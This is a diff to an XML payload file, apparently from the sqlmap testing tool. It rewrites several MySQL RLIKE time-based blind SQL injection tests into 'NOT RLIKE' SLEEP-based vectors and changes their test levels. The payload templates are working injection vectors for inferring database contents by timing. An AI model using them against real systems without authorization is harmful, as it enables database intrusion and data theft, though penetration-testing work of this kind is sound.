@@ -335,13 +335,13 @@
     <test>
         <title>MySQL &gt;= 5.0.12 RLIKE time-based blind</title>
         <stype>5</stype>
-        <level>2</level>
+        <level>3</level>
         <risk>1</risk>
         <clause>1,2,3,9</clause>
         <where>1</where>
-        <vector>RLIKE (SELECT [RANDNUM]=IF(([INFERENCE]),!SLEEP([SLEEPTIME]),[RANDNUM]))</vector>
+        <vector>NOT RLIKE (SELECT [RANDNUM]-IF(([INFERENCE]),SLEEP([SLEEPTIME]),0))</vector>
         <request>
-            <payload>RLIKE !SLEEP([SLEEPTIME])</payload>
+            <payload>NOT RLIKE ([RANDNUM]-SLEEP([SLEEPTIME]))</payload>
         </request>
         <response>
             <time>[SLEEPTIME]</time>
@@ -359,9 +359,9 @@
         <risk>1</risk>
         <clause>1,2,3,9</clause>
         <where>1</where>
-        <vector>RLIKE (SELECT [RANDNUM]=IF(([INFERENCE]),!SLEEP([SLEEPTIME]),[RANDNUM]))</vector>
+        <vector>NOT RLIKE (SELECT [RANDNUM]-IF(([INFERENCE]),SLEEP([SLEEPTIME]),0))</vector>
         <request>
-            <payload>RLIKE !SLEEP([SLEEPTIME])</payload>
+            <payload>NOT RLIKE ([RANDNUM]-SLEEP([SLEEPTIME]))</payload>
             <comment>#</comment>
         </request>
         <response>
@@ -376,13 +376,13 @@
      <test>
         <title>MySQL &gt;= 5.0.12 RLIKE time-based blind (query SLEEP)</title>
         <stype>5</stype>
-        <level>3</level>
+        <level>1</level>
         <risk>1</risk>
         <clause>1,2,3,9</clause>
         <where>1</where>
-        <vector>RLIKE (SELECT [RANDNUM] FROM (SELECT(!SLEEP([SLEEPTIME]-(IF([INFERENCE],0,[SLEEPTIME])))))[RANDSTR])</vector>
+        <vector>NOT RLIKE (SELECT [RANDNUM] FROM (SELECT(SLEEP([SLEEPTIME]-(IF([INFERENCE],0,[SLEEPTIME])))))[RANDSTR])</vector>
         <request>
-            <payload>RLIKE (SELECT [RANDNUM] FROM (SELECT(!SLEEP([SLEEPTIME])))[RANDSTR])</payload>
+            <payload>NOT RLIKE (SELECT [RANDNUM] FROM (SELECT(SLEEP([SLEEPTIME])))[RANDSTR])</payload>
         </request>
         <response>
             <time>[SLEEPTIME]</time>
@@ -400,9 +400,9 @@
         <risk>1</risk>
         <clause>1,2,3,9</clause>
         <where>1</where>
-        <vector>RLIKE (SELECT [RANDNUM] FROM (SELECT(!SLEEP([SLEEPTIME]-(IF([INFERENCE],0,[SLEEPTIME])))))[RANDSTR])</vector>
+        <vector>NOT RLIKE (SELECT [RANDNUM] FROM (SELECT(SLEEP([SLEEPTIME]-(IF([INFERENCE],0,[SLEEPTIME])))))[RANDSTR])</vector>
         <request>
-            <payload>RLIKE (SELECT [RANDNUM] FROM (SELECT(!SLEEP([SLEEPTIME])))[RANDSTR])</payload>
+            <payload>NOT RLIKE (SELECT [RANDNUM] FROM (SELECT(SLEEP([SLEEPTIME])))[RANDSTR])</payload>
             <comment>#</comment>
         </request>
         <response>
